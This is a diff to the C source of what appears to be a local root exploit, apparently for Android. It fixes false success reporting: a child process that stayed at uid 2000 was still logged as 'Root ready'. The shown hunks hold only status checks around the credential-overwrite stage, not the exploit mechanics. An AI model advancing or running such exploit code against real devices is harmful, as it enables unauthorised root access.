@@ -3499,6 +3499,10 @@ int main(int argc, char **argv)
     close(go_fd);
     logf("[+] cred writes landed, child released\n");
 
+    /* 1 when the child's own report says it reached euid 0; a failed child
+     * must not print the hit marker below (2026-11-29: the CN run showed
+     * "Root 已就绪" while the child had stayed uid 2000). */
+    int child_rooted = 0;
     {
         struct child_report rep;
         struct pollfd pf = {.fd = st_fd, .events = POLLIN};
@@ -3514,6 +3518,8 @@ int main(int argc, char **argv)
                  rep.ruid, rep.reuid, rep.rsuid);
             if (rep.setuid_ret != 0 || rep.reuid != 0)
                 logf("[!] child did not reach euid 0\n");
+            else
+                child_rooted = 1;
         }
         else
         {
@@ -3527,8 +3533,15 @@ int main(int argc, char **argv)
         if (waitpid(C, &st, 0) == C)
             logf("[+] child exit status=%#x\n", st);
     }
+    /* A failed child must not print the hit marker: the parked process holds
+     * the page either way, but the app reads "fake cred page held" as a hit
+     * (2026-11-29, the CN run showed Root ready with uid=2000). */
     if (g_fake_stage)
+    {
+        if (!child_rooted)
+            park_forever("child did not reach euid 0");
         hold_forever();
+    }
     if (g_held)
         park_forever("root shell finished; failed-plant zombies are held");
     logf("[+] done\n");
